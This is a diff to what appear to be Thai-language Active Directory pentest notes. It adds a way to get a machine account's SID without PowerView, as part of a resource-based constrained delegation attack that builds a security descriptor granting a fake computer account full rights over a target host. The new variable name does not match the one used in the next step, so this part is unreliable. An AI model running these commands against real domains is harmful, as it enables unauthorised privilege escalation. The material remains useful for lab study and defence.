@@ -38,7 +38,13 @@ Get-DomainComputer -Identity TARGET-PC | Get-ObjectAcl -ResolveGUIDs | Where-Obj
 
 ```powershell
 $FAKE01_SID = Get-DomainComputer FAKE01 -Properties objectsid | Select -Expand objectsid
+```
+หรือ ไม่ต้องใช้ Powerview
+```powershell
+$FAKE01SID = ([System.Security.Principal.NTAccount]"dcorp\FAKE01$").Translate([System.Security.Principal.SecurityIdentifier]).Value
+```
 
+```powershell
 $SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$FAKE01_SID)"
 
 $SDBytes = New-Object byte[] ($SD.BinaryLength)
